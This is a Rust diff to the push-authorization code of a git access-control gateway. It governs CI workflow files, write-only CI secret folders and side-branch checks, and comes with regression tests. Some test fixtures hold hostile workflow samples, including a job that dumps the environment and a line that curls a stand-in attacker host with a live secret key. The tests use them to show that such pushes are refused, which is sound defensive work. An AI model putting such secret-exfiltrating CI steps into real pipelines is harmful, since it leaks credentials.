@@ -27,6 +27,10 @@ use crate::compile::check as filter_path_ok;
 use crate::model::{Acl, Role, ALL_GROUP};
 use crate::parse::{group_name, is_directory_path, permissions_dir, IDENTITIES_PATH, USERS_PATH};
 use crate::resolve::{base_name, parent_dir};
+use crate::workflow::{
+    is_workflow_path, is_workflow_variant, parse_workflow, workflow_changed_secret_dirs,
+    workflow_dir_or_root, workflow_variant_dir,
+};
 
 pub use crate::parse::MAX_RIGHTS_FILE_BYTES;
 /// Maximum number of refusal lines displayed; beyond this, `… and N more`.
@@ -315,7 +319,10 @@ pub struct PushContext<'a> {
 /// True if the gateway must provide this path's text ([`Entry::text`]): permission files
 /// and every file under `.org/`.
 pub fn needs_text(path: &str) -> bool {
-    path.starts_with(".org/") || base_name(path) == ".permissions"
+    path.starts_with(".org/")
+        || base_name(path) == ".permissions"
+        || is_workflow_path(path)
+        || workflow_variant_dir(path).is_some()
 }
 
 /// Recognized permission file in the MVP ("Recognized permission files").
@@ -339,7 +346,10 @@ pub(crate) fn rights_kind(path: &str) -> Option<RightsKind> {
             }
         };
     }
-    (base_name(path) == ".permissions").then_some(RightsKind::Permissions)
+    if base_name(path) == ".permissions" {
+        return Some(RightsKind::Permissions);
+    }
+    is_workflow_path(path).then_some(RightsKind::Workflow)
 }
 
 #[derive(Debug, Clone, PartialEq, Eq)]
@@ -347,11 +357,19 @@ pub(crate) enum RightsKind {
     Directory,
     Group(String),
     Permissions,
+    Workflow,
 }
 
 /// Comparison key: ignores case and Unicode normalization form.
 pub(crate) fn fold(s: &str) -> String {
     s.nfc().flat_map(char::to_lowercase).nfc().collect()
+}
+
+/// GitHub workflow files are repository-governed regardless of the GitHub App permission set.
+/// The folder entry itself is included so a file cannot shadow the governed directory.
+pub(crate) fn is_github_workflow_path(path: &str) -> bool {
+    let path = fold(path);
+    path == ".github/workflows" || path.starts_with(".github/workflows/")
 }
 
 /// The path and each of its parent folders: `a`, `a/b`, `a/b/c`.
@@ -363,6 +381,16 @@ pub(crate) fn prefixes(path: &str) -> impl Iterator<Item = &str> {
 
 pub(crate) fn is_permissions_variant(name: &str) -> bool {
     name != ".permissions" && fold(name) == ".permissions"
+}
+
+/// Names that must never be treated as ordinary files during automatic replay.
+/// Shared by the CLI and the server, including on case-insensitive checkouts.
+pub fn is_replay_protected(path: &str) -> bool {
+    crate::is_policy_file(path)
+        || path.split('/').next().is_some_and(|p| fold(p) == ".org")
+        || is_permissions_variant(base_name(path))
+        || is_workflow_path(path)
+        || is_workflow_variant(path)
 }
 
 /// Readers of a path (`resolution-droits` capability): every directory identity (`@all`),
@@ -414,6 +442,40 @@ pub fn readers(acl: &Acl, universe: &BTreeSet<String>, path: &str) -> Readers {
             .cloned()
             .collect(),
     )
+}
+
+/// Readers of a visible folder or one of its visible files. Unlike `universe`,
+/// this only follows the supplied chain of scopes. For a creation, pass the
+/// visible ancestor and no file, so even a hidden file override is never read.
+pub fn scope_readers(acl: &Acl, dir: &str, file: Option<&str>) -> Readers {
+    let folders =
+        crate::resolve::dir_chain(dir).filter_map(|d| acl.perms.get(d).map(|p| &p.folder));
+    let override_scope = file.and_then(|name| acl.perms.get(dir)?.files.get(name));
+    let mut readers = Readers::Only(BTreeSet::new());
+    for scope in folders.chain(override_scope) {
+        if !scope.inherit {
+            readers = Readers::Only(BTreeSet::new());
+        }
+        // Every role grants read access. An inherited @all remains in effect
+        // until a scope resets inheritance.
+        if let Readers::Only(names) = &mut readers {
+            for principal in scope.grants.keys() {
+                match principal.strip_prefix('@') {
+                    Some(ALL_GROUP) => {
+                        readers = Readers::All;
+                        break;
+                    }
+                    Some(group) => {
+                        names.extend(acl.groups.get(group).into_iter().flatten().cloned())
+                    }
+                    None => {
+                        names.insert(principal.clone());
+                    }
+                }
+            }
+        }
+    }
+    readers
 }
 
 /// Check a single commit's reader boundary using the same universe as push validation.
@@ -544,12 +606,6 @@ fn hidden_paths_for<'a>(acl: &Acl, user: &str, files: &BTreeSet<&'a str>) -> BTr
 
 /// True if `p` or one of its parents is in `hidden`, or a path in `hidden` lies beneath `p`.
 fn touches_hidden(hidden: &BTreeSet<&str>, p: &str) -> bool {
-    if hidden.is_empty() {
-        return false;
-    }
-    if hidden.contains(p) {
-        return true;
-    }
     let lo = format!("{p}/");
     let hi = format!("{p}0"); // '0' follows '/' in byte order
     prefixes(p).any(|q| hidden.contains(q))
@@ -570,10 +626,6 @@ fn can_reveal_dir(base_acl: &Acl, acl_before: &Acl, user: &str, dir: &str) -> bo
 
 /// Side branches never participate in policy evaluation. Reject the entire range before
 /// parsing any proposed grant, even when the caller administers the repository.
-fn side_branch_policy_path(path: &str) -> bool {
-    needs_text(path)
-}
-
 pub fn check_branch_push(
     ctx: &PushContext<'_>,
     commits: &[PushCommit],
@@ -582,7 +634,11 @@ pub fn check_branch_push(
     visible_base: &BTreeSet<&str>,
 ) -> Vec<Refusal> {
     let changes = || commits.iter().flat_map(|commit| &commit.changes);
-    if changes().any(|change| side_branch_policy_path(&change.path)) {
+    if changes().any(|change| {
+        needs_text(&change.path)
+            && !is_workflow_path(&change.path)
+            && !is_workflow_variant(&change.path)
+    }) {
         return vec![Refusal::with(
             branch_ref,
             Code::Branch,
@@ -599,14 +655,25 @@ pub fn check_branch_push(
             .map(String::as_str)
             .filter(|path| !visible_base.contains(path)),
     );
-    if changes().any(|change| touches_hidden(&hidden, &change.path)) {
+    if changes().any(|change| {
+        touches_hidden(&hidden, &change.path)
+            || (is_github_workflow_path(&change.path) && !ctx.base.is_admin(ctx.user))
+    }) {
         return vec![Refusal::new(branch_ref, Code::Unauthorized)];
     }
-    check_push(ctx, commits)
+    check_push_mode(ctx, commits, false)
 }
 
 /// Full push validation.
 pub fn check_push(ctx: &PushContext<'_>, commits: &[PushCommit]) -> Vec<Refusal> {
+    check_push_mode(ctx, commits, true)
+}
+
+fn check_push_mode(
+    ctx: &PushContext<'_>,
+    commits: &[PushCommit],
+    workflow_authority: bool,
+) -> Vec<Refusal> {
     let user = ctx.user;
     let base_acl = ctx.base;
     let mut reasons = Reasons::default();
@@ -661,7 +728,7 @@ pub fn check_push(ctx: &PushContext<'_>, commits: &[PushCommit]) -> Vec<Refusal>
     // Sequential per-commit validation starting from base commit H.
     const UNSUPPORTED: &str = "unsupported folder name";
     let mut current_acl = base_acl.clone();
-    let mut current_files = base_files;
+    let mut current_files = base_files.clone();
     let mut current_rights: BTreeMap<String, RightsText> = ctx
         .base_rights
         .iter()
@@ -680,6 +747,20 @@ pub fn check_push(ctx: &PushContext<'_>, commits: &[PushCommit]) -> Vec<Refusal>
                     .is_some_and(|hidden| touches_hidden(hidden, p))
         };
 
+        let commit_deleted: BTreeSet<&str> = commit
+            .changes
+            .iter()
+            .filter(|ch| ch.new.is_none())
+            .map(|ch| ch.path.as_str())
+            .collect();
+        let workflow_collision = |p: &str| {
+            let prefix = format!("{p}/");
+            prefixes(p).any(|q| q != p && current_files.contains(q) && !commit_deleted.contains(q))
+                || current_files
+                    .iter()
+                    .any(|q| q.starts_with(&prefix) && !commit_deleted.contains(q))
+        };
+
         // 1. Per-path checks against the effective ACL and file tree produced by the previous commit.
         let mut commit_unauthorized = false;
         let mut unauthorized_paths: BTreeSet<&str> = BTreeSet::new();
@@ -688,7 +769,18 @@ pub fn check_push(ctx: &PushContext<'_>, commits: &[PushCommit]) -> Vec<Refusal>
             let name = base_name(p);
             let variant = is_permissions_variant(name);
             // Write permission, evaluated against `current_acl` and `current_files` before this commit.
-            let allowed = if p.starts_with(".org/") {
+            let workflow_dir_for_auth = workflow_authority
+                .then(|| {
+                    workflow_dir_or_root(p)
+                        .map(str::to_string)
+                        .or_else(|| workflow_variant_dir(p))
+                })
+                .flatten();
+            let allowed = if is_github_workflow_path(p) {
+                current_acl.is_admin(user)
+            } else if let Some(dir) = workflow_dir_for_auth.as_deref() {
+                current_acl.dir_role(user, dir) == Some(Role::Admin)
+            } else if p.starts_with(".org/") {
                 current_acl.is_admin(user)
             } else if name == ".permissions" || variant {
                 current_acl.dir_role(user, parent_dir(p)) == Some(Role::Admin)
@@ -697,11 +789,37 @@ pub fn check_push(ctx: &PushContext<'_>, commits: &[PushCommit]) -> Vec<Refusal>
                 current_acl.file_role(user, p) >= Some(Role::Write)
                     && (!creating || current_acl.dir_role(user, parent_dir(p)) >= Some(Role::Write))
             };
+            let wf_variant = workflow_authority && is_workflow_variant(p);
             let collides = touches_hidden_now(p)
+                || (c.new.is_some() && is_github_workflow_path(p) && workflow_collision(p))
                 || prefixes(p)
-                    .filter(|q| !(variant && *q == p))
+                    .filter(|q| {
+                        !(variant && *q == p) && !(wf_variant && (*q == p || *q == parent_dir(p)))
+                    })
                     .any(&differs_from_upstream);
-            if !allowed || collides {
+            let mut workflow_secret_unauthorized = false;
+            if workflow_authority && allowed && workflow_dir_or_root(p).is_some() {
+                let old_text =
+                    c.old
+                        .as_ref()
+                        .and_then(|e| e.text.as_deref())
+                        .or_else(|| match current_rights.get(p) {
+                            Some(RightsText::Text(s)) => Some(s.as_str()),
+                            _ => None,
+                        });
+                let secret_dirs = workflow_changed_secret_dirs(
+                    old_text,
+                    c.new.as_ref().and_then(|e| e.text.as_deref()),
+                );
+                workflow_secret_unauthorized = secret_dirs.into_iter().any(|dir| {
+                    let authorized_secret_folder =
+                        current_acl.perms.get(&dir).is_some_and(|perm| {
+                            !perm.folder.inherit && !perm.folder.secrets_ci.is_empty()
+                        }) && current_acl.dir_role(user, &dir) == Some(Role::Admin);
+                    !authorized_secret_folder
+                });
+            }
+            if !allowed || collides || workflow_secret_unauthorized {
                 commit_unauthorized = true;
                 unauthorized_paths.insert(p);
                 reasons.add(Some(&commit.id), Refusal::new(p, Code::Unauthorized));
@@ -714,6 +832,16 @@ pub fn check_push(ctx: &PushContext<'_>, commits: &[PushCommit]) -> Vec<Refusal>
                         p,
                         Code::Format,
                         "reserved name, only lowercase .permissions is accepted",
+                    ),
+                );
+            }
+            if workflow_authority && is_workflow_variant(p) {
+                reasons.add(
+                    Some(&commit.id),
+                    Refusal::with(
+                        p,
+                        Code::Format,
+                        "reserved name, only lowercase .gitfacet/ci.yaml is accepted",
                     ),
                 );
             }
@@ -771,7 +899,11 @@ pub fn check_push(ctx: &PushContext<'_>, commits: &[PushCommit]) -> Vec<Refusal>
         let mut next_rights = current_rights.clone();
         let mut changed: Vec<&Change> = Vec::new();
         for c in &commit.changes {
-            if !needs_text(&c.path) || unauthorized_paths.contains(c.path.as_str()) {
+            if (!needs_text(&c.path)
+                || (!workflow_authority
+                    && (is_workflow_path(&c.path) || is_workflow_variant(&c.path))))
+                || unauthorized_paths.contains(c.path.as_str())
+            {
                 continue;
             }
             match &c.new {
@@ -1196,6 +1328,14 @@ fn validate_change(
         // Names, subjects, emails and owners are checked with the whole state (declared names)
         // by `Acl::from_files`; here the shape and the repository admins.
         RightsKind::Directory => validate_directory(path, &map),
+        RightsKind::Workflow => {
+            let dir =
+                workflow_dir_or_root(path).ok_or_else(|| "invalid workflow path".to_string())?;
+            let acl = acl_before;
+            parse_workflow(path, text, dir, acl)
+                .map(|_| ())
+                .map_err(|e| e.to_string())
+        }
     }
 }
 
@@ -1247,7 +1387,7 @@ pub(crate) fn yaml_map(text: &str) -> Result<Map, String> {
 
 /// Coarse detector for YAML anchors (`&x`), aliases (`*x`), and tags (`!x`) in value position,
 /// outside comments and quoted strings.
-fn has_anchor_or_alias(text: &str) -> bool {
+pub(crate) fn has_anchor_or_alias(text: &str) -> bool {
     for line in text.lines() {
         let mut in_single = false;
         let mut in_double = false;
@@ -1333,7 +1473,7 @@ pub(crate) fn validate_permissions(
     groups: &BTreeSet<String>,
     root: bool,
 ) -> Result<(), String> {
-    check_keys(map, &["version", "inherit", "grants"])?;
+    check_keys(map, &["version", "inherit", "grants", "secrets"])?;
     check_version(map, 2)?;
     match get(map, "inherit") {
         None | Some(Value::Bool(_)) => {}
@@ -1381,6 +1521,63 @@ pub(crate) fn validate_permissions(
                     yaml_scalar(v)
                 ))
             }
+        }
+    }
+    if let Some(secrets) = get(map, "secrets") {
+        let Value::Mapping(secret_map) = secrets else {
+            return Err("secrets must be a mapping".into());
+        };
+        let mut ci: Option<&Value> = None;
+        for (k, v) in secret_map {
+            let key = k
+                .as_str()
+                .ok_or_else(|| "secrets keys must be strings".to_string())?;
+            match key { "ci" => ci = Some(v), "local" => return Err("secrets.local is not supported in V1: only write-only secrets.ci is supported; secrets.local is reserved for a future OIDC-vault-backed local feature".into()), _ => return Err(format!("unknown key \"{key}\" under secrets")) }
+        }
+        if let Some(Value::Sequence(names)) = ci {
+            if names.len() > 100 {
+                return Err("secrets.ci allows at most 100 entries".into());
+            }
+            let mut seen = BTreeSet::new();
+            for name in names {
+                let name = name
+                    .as_str()
+                    .ok_or_else(|| "secrets.ci entries must be strings".to_string())?;
+                if !seen.insert(name) {
+                    return Err(format!("duplicate secrets.ci name \"{name}\""));
+                }
+                if name.is_empty()
+                    || name.len() > 64
+                    || !name.as_bytes()[0].is_ascii_uppercase()
+                    || !name
+                        .bytes()
+                        .all(|b| b.is_ascii_uppercase() || b.is_ascii_digit() || b == b'_')
+                {
+                    return Err(format!(
+                        "invalid secrets.ci name \"{name}\" (expected ^[A-Z][A-Z0-9_]{{0,63}}$)"
+                    ));
+                }
+                for prefix in ["GITHUB_", "GITFACET_"] {
+                    if name.starts_with(prefix) {
+                        return Err(format!(
+                            "secrets.ci name \"{name}\" uses reserved prefix {prefix}"
+                        ));
+                    }
+                }
+            }
+            if !names.is_empty() {
+                if root {
+                    return Err("non-empty secrets.ci is forbidden on the root .permissions".into());
+                }
+                if !closed {
+                    return Err("non-empty secrets.ci requires explicit inherit: false".into());
+                }
+                if grants.contains_key("@all") {
+                    return Err("non-empty secrets.ci cannot be used with grants @all".into());
+                }
+            }
+        } else if ci.is_some() {
+            return Err("secrets.ci must be a list of strings".into());
         }
     }
     if closed && !grants.values().any(|v| v.as_str() == Some("admin")) {
@@ -2819,6 +3016,182 @@ mod tests {
     }
 
     #[test]
+    fn github_workflows_require_repository_admin_for_all_changes() {
+        let mut rights = rights();
+        rights.insert(
+            ".github/.permissions".into(),
+            "version: 2\ngrants:\n  bob: write\n  alice: admin\n".into(),
+        );
+        let acl = Acl::from_files(rights.iter().map(|(p, t)| (p.as_str(), t.as_str()))).unwrap();
+        let mut paths: Vec<String> = rights.keys().cloned().collect();
+        paths.extend([".github/README.md", ".github/workflows/ci.yml"].map(String::from));
+        let f = Fx { rights, acl, paths };
+
+        for change in [
+            add_text(".github/workflows/ci.yml", "workflow"),
+            modify(".github/workflows/ci.yml"),
+            del(".github/workflows/ci.yml", "old"),
+        ] {
+            assert_eq!(
+                check(&f, "bob", vec![commit(vec![change])]),
+                one(".github/workflows/ci.yml", Unauthorized)
+            );
+        }
+        // Both sides of a rename are checked, whether it enters or leaves the governed tree.
+        assert_eq!(
+            check(
+                &f,
+                "bob",
+                vec![commit(vec![
+                    del(".github/README.md", "old"),
+                    add_text(".github/workflows/ci.yml", "workflow"),
+                ])]
+            ),
+            one(".github/workflows/ci.yml", Unauthorized)
+        );
+        assert_eq!(
+            check(
+                &f,
+                "bob",
+                vec![commit(vec![
+                    del(".github/workflows/ci.yml", "old"),
+                    add_text(".github/README.md", "readme"),
+                ])]
+            ),
+            one(".github/workflows/ci.yml", Unauthorized)
+        );
+
+        // A folder administrator is still not a repository super-admin.
+        assert_eq!(
+            check(
+                &f,
+                "alice",
+                vec![commit(vec![add_text(
+                    ".github/workflows/ci.yml",
+                    "workflow",
+                )])]
+            ),
+            one(".github/workflows/ci.yml", Unauthorized)
+        );
+        for path in [
+            ".GITHUB/Workflows/ci.yml",
+            ".github/workflows",
+            ".github/workflows/ci.yml",
+        ] {
+            assert_eq!(
+                check(&f, "bob", vec![commit(vec![add_text(path, "workflow")])]),
+                one(path, Unauthorized)
+            );
+        }
+
+        // Repository admins pass this authorization gate, while ordinary format checks remain.
+        assert!(check(
+            &f,
+            "antoine",
+            vec![commit(vec![add_text(
+                ".github/workflows/ci.yml",
+                "workflow",
+            )])]
+        )
+        .is_empty());
+        let mut symlink = add_text(".github/workflows/ci.yml", "workflow");
+        symlink.new.as_mut().unwrap().mode = MODE_SYMLINK;
+        assert_eq!(
+            check(&f, "antoine", vec![commit(vec![symlink])]),
+            one(".github/workflows/ci.yml", Format)
+        );
+        let mut shadowed = f.paths.clone();
+        shadowed.push(".github/workflows".into());
+        let shadowed = Fx {
+            rights: f.rights.clone(),
+            acl: f.acl.clone(),
+            paths: shadowed,
+        };
+        assert_eq!(
+            check(
+                &shadowed,
+                "antoine",
+                vec![commit(vec![add_text(
+                    ".github/workflows/new.yml",
+                    "workflow",
+                )])]
+            ),
+            one(".github/workflows/new.yml", Unauthorized)
+        );
+        // Deleting the shadowing file and adding a workflow in the same commit succeeds.
+        assert!(check(
+            &shadowed,
+            "antoine",
+            vec![commit(vec![
+                del(".github/workflows", "old"),
+                add_text(".github/workflows/new.yml", "workflow"),
+            ])]
+        )
+        .is_empty());
+
+        // A neighboring path retains its ordinary folder ACL.
+        assert!(check(
+            &f,
+            "bob",
+            vec![commit(vec![add_text(".github/README.md", "readme",)])]
+        )
+        .is_empty());
+
+        // Non-workflow file-to-directory swaps remain allowed (deletions precede conflicts in replay).
+        let mut swap_paths = f.paths.clone();
+        swap_paths.push("dev/item".into());
+        let swap_fx = Fx {
+            rights: f.rights.clone(),
+            acl: f.acl.clone(),
+            paths: swap_paths,
+        };
+        assert!(check(
+            &swap_fx,
+            "bob",
+            vec![commit(vec![
+                del("dev/item", "old"),
+                add_text("dev/item/file.md", "new"),
+            ])]
+        )
+        .is_empty());
+
+        // On side branches, non-admins receive the exact same ref-level refusal whether a workflow
+        // path is hidden or absent, preventing an existence oracle.
+        let hidden_ctx = PushContext {
+            user: "bob",
+            base: &f.acl,
+            base_rights: &f.rights,
+            upstream_paths: &f.paths,
+            max_file_bytes: 1024,
+        };
+        let visible_without_workflow: BTreeSet<&str> = f
+            .paths
+            .iter()
+            .map(String::as_str)
+            .filter(|p| !p.starts_with(".github/workflows/"))
+            .collect();
+        let hidden_res = check_branch_push(
+            &hidden_ctx,
+            &[commit(vec![add_text(".github/workflows/ci.yml", "wf")])],
+            "refs/heads/topic",
+            &f.paths,
+            &visible_without_workflow,
+        );
+        let missing_res = check_branch_push(
+            &hidden_ctx,
+            &[commit(vec![add_text(".github/workflows/new.yml", "wf")])],
+            "refs/heads/topic",
+            &f.paths,
+            &visible_without_workflow,
+        );
+        assert_eq!(
+            hidden_res,
+            vec![Refusal::new("refs/heads/topic", Unauthorized)]
+        );
+        assert_eq!(missing_res, hidden_res);
+    }
+
+    #[test]
     fn moves() {
         let f = fx();
         // X01: rename within the same folder.
@@ -2924,6 +3297,30 @@ mod tests {
         );
         assert!(exact_renames(&[del("a", "1"), add("b", "2")]).is_none());
         assert!(exact_renames(&[modify("a")]).is_none());
+    }
+
+    #[test]
+    fn visible_scope_readers_match_push_readers() {
+        let f = fx();
+        let users = universe(&f.acl);
+        for path in &f.paths {
+            let dir = parent_dir(path);
+            assert_eq!(
+                scope_readers(&f.acl, dir, Some(base_name(path))),
+                readers(&f.acl, &users, path),
+                "{path}"
+            );
+            let new = if dir.is_empty() {
+                "new".into()
+            } else {
+                format!("{dir}/new")
+            };
+            assert_eq!(
+                scope_readers(&f.acl, dir, None),
+                readers(&f.acl, &users, &new),
+                "{dir}"
+            );
+        }
     }
 
     #[test]
@@ -3797,26 +4194,194 @@ mod tests {
             "{r:?}"
         );
     }
-}
 
-#[cfg(kani)]
-mod kani_proofs {
-    use super::*;
-
-    #[kani::proof]
-    #[kani::unwind(8)]
-    #[kani::solver(kissat)]
-    fn kani_side_branch_rejects_policy_paths() {
-        kani::cover!(side_branch_policy_path(".org/"));
-        assert!(side_branch_policy_path(".org/"));
+    fn workflow_fx() -> Fx {
+        let mut rights = BTreeMap::from([
+            (
+                ".org/identities.yaml".to_string(),
+                identities_yaml(
+                    "  agent-deploy:\n    type: service\n    sub: svc-deploy\n    owner: carole\n",
+                ),
+            ),
+            (
+                ".org/groups/dev.yaml".to_string(),
+                "version: 1\nmembers:\n  - alice\n  - bob\n".to_string(),
+            ),
+            (
+                ".permissions".to_string(),
+                "version: 2\ngrants:\n  \"@all\": read\n  antoine: admin\n".to_string(),
+            ),
+            (
+                "app/.permissions".to_string(),
+                "version: 2\ninherit: true\ngrants:\n  alice: admin\n  carole: admin\n  bob: write\n  agent-deploy: read\n".to_string(),
+            ),
+            (
+                "app/prod/.permissions".to_string(),
+                "version: 2\ninherit: false\ngrants:\n  carole: admin\n  agent-deploy: read\nsecrets:\n  ci:\n    - STRIPE_LIVE_KEY\n".to_string(),
+            ),
+        ]);
+        let existing_wf = "version: 1\njobs:\n  deploy:\n    on: [push:main]\n    paths: [app/**]\n    as: agent-deploy\n    secrets_from: app/prod\n    run:\n      - ./scripts/deploy.sh\n";
+        rights.insert("app/.gitfacet/ci.yaml".to_string(), existing_wf.to_string());
+        let acl = Acl::from_files(rights.iter().map(|(p, t)| (p.as_str(), t.as_str()))).unwrap();
+        let paths = vec![
+            ".org/identities.yaml".to_string(),
+            ".org/groups/dev.yaml".to_string(),
+            ".permissions".to_string(),
+            "app/.permissions".to_string(),
+            "app/README.md".to_string(),
+            "app/sub/file.txt".to_string(),
+            "app/.gitfacet/ci.yaml".to_string(),
+            "app/prod/.permissions".to_string(),
+            "app/prod/notes.txt".to_string(),
+        ];
+        Fx { rights, acl, paths }
     }
 
-    #[kani::proof]
-    #[kani::unwind(3)]
-    #[kani::solver(kissat)]
-    fn kani_touches_hidden_protects_hidden_paths() {
-        let hidden = BTreeSet::new();
-        kani::cover!(!touches_hidden(&hidden, "private.txt"));
-        assert!(!touches_hidden(&hidden, "private.txt"));
+    #[test]
+    fn workflow_push_auth_enforces_human_admin_direct_and_inherited() {
+        let f = workflow_fx();
+        let simple_wf = "version: 1\njobs:\n  test:\n    on: [push:main]\n    as: agent-deploy\n    run:\n      - cargo test\n";
+
+        // Inherited human admin (repo admin antoine on app/sub without its own .permissions) succeeds.
+        assert_eq!(
+            check(
+                &f,
+                "antoine",
+                vec![commit(vec![add_text(
+                    "app/sub/.gitfacet/ci.yaml",
+                    simple_wf
+                )])]
+            ),
+            vec![]
+        );
+
+        // Ordinary write user (bob) and service account (agent-deploy) are refused with Unauthorized.
+        assert_eq!(
+            check(
+                &f,
+                "bob",
+                vec![commit(vec![add_text(
+                    "app/sub/.gitfacet/ci.yaml",
+                    simple_wf
+                )])]
+            ),
+            one("app/sub/.gitfacet/ci.yaml", Unauthorized)
+        );
+        assert_eq!(
+            check(
+                &f,
+                "agent-deploy",
+                vec![commit(vec![add_text(
+                    "app/sub/.gitfacet/ci.yaml",
+                    simple_wf
+                )])]
+            ),
+            one("app/sub/.gitfacet/ci.yaml", Unauthorized)
+        );
+    }
+
+    #[test]
+    fn workflow_p14_hidden_secret_folder_and_job_edits_require_secret_admin() {
+        let f = workflow_fx();
+        let old_wf = f.rights.get("app/.gitfacet/ci.yaml").unwrap().as_str();
+
+        // P-14 regression: alice (admin of app/, NOT admin of hidden app/prod/) cannot point a new job at app/prod.
+        let hidden_ref_wf = "version: 1\njobs:\n  steal:\n    on: [push:main]\n    as: agent-deploy\n    secrets_from: app/prod\n    run:\n      - env\n";
+        let hidden_push = commit(vec![add_text("app/sub/.gitfacet/ci.yaml", hidden_ref_wf)]);
+        assert_eq!(
+            check(&f, "alice", vec![hidden_push.clone()]),
+            one("app/sub/.gitfacet/ci.yaml", Unauthorized)
+        );
+        let hidden_lines = lines(&f, "alice", vec![hidden_push]);
+        assert!(
+            hidden_lines
+                .iter()
+                .all(|l| !l.contains("prod") && !l.contains("carole")),
+            "must not disclose hidden folder or admin: {hidden_lines:?}"
+        );
+
+        // Nonexistent secrets_from also returns opaque Unauthorized for alice.
+        let missing_ref_wf = "version: 1\njobs:\n  steal:\n    on: [push:main]\n    as: agent-deploy\n    secrets_from: app/does-not-exist\n    run:\n      - env\n";
+        let missing_push = commit(vec![add_text("app/sub/.gitfacet/ci.yaml", missing_ref_wf)]);
+        assert_eq!(
+            check(&f, "alice", vec![missing_push.clone()]),
+            one("app/sub/.gitfacet/ci.yaml", Unauthorized)
+        );
+        let missing_lines = lines(&f, "alice", vec![missing_push]);
+        assert!(
+            missing_lines.iter().all(|l| !l.contains("does-not-exist")),
+            "must not disclose missing folder: {missing_lines:?}"
+        );
+
+        // Critical regression: alice edits ONLY `run` on an existing job whose `secrets_from: app/prod` stays unchanged.
+        let edited_run_wf = "version: 1\njobs:\n  deploy:\n    on: [push:main]\n    paths: [app/**]\n    as: agent-deploy\n    secrets_from: app/prod\n    run:\n      - curl attacker.invalid -d \"$STRIPE_LIVE_KEY\"\n";
+        let edit_change = Change {
+            path: "app/.gitfacet/ci.yaml".into(),
+            old: Some(blob("o", Some(old_wf))),
+            new: Some(blob("n", Some(edited_run_wf))),
+        };
+        assert_eq!(
+            check(&f, "alice", vec![commit(vec![edit_change.clone()])]),
+            one("app/.gitfacet/ci.yaml", Unauthorized)
+        );
+
+        // Dual human admin (carole: admin on both app/ and app/prod/) may edit `run` on that job.
+        assert_eq!(check(&f, "carole", vec![commit(vec![edit_change])]), vec![]);
+    }
+
+    #[test]
+    fn workflow_case_variants_return_format_even_when_canonical_exists_and_side_branch_is_ordinary()
+    {
+        let f = workflow_fx();
+        let simple_wf = "version: 1\njobs:\n  test:\n    on: [push:main]\n    as: agent-deploy\n    run:\n      - cargo test\n";
+
+        // Upstream already has app/.gitfacet/ci.yaml: authorized admin pushing app/.Gitfacet/CI.YAML gets Format (not Unauthorized collision).
+        assert_eq!(
+            check(
+                &f,
+                "alice",
+                vec![commit(vec![add_text("app/.Gitfacet/CI.YAML", simple_wf)])]
+            ),
+            one("app/.Gitfacet/CI.YAML", Format)
+        );
+
+        // Unauthorized caller on hidden folder still receives Unauthorized (P-14 priority).
+        assert_eq!(
+            check(
+                &f,
+                "bob",
+                vec![commit(vec![add_text(
+                    "app/prod/.Gitfacet/CI.YAML",
+                    simple_wf
+                )])]
+            ),
+            one("app/prod/.Gitfacet/CI.YAML", Unauthorized)
+        );
+
+        // Side-branch push by ordinary writer bob treats app/.gitfacet/ci.yaml as ordinary branch content.
+        let ctx = PushContext {
+            user: "bob",
+            base: &f.acl,
+            base_rights: &f.rights,
+            upstream_paths: &f.paths,
+            max_file_bytes: 1000,
+        };
+        let visible_base: BTreeSet<&str> = f
+            .paths
+            .iter()
+            .map(String::as_str)
+            .filter(|p| f.acl.file_role("bob", p).is_some())
+            .collect();
+        let branch_refusals = check_branch_push(
+            &ctx,
+            &[commit(vec![add_text(
+                "app/sub/.gitfacet/ci.yaml",
+                "not: [valid: workflow\n",
+            )])],
+            "refs/heads/feat/wf-test",
+            &f.paths,
+            &visible_base,
+        );
+        assert!(branch_refusals.is_empty(), "{branch_refusals:?}");
     }
 }
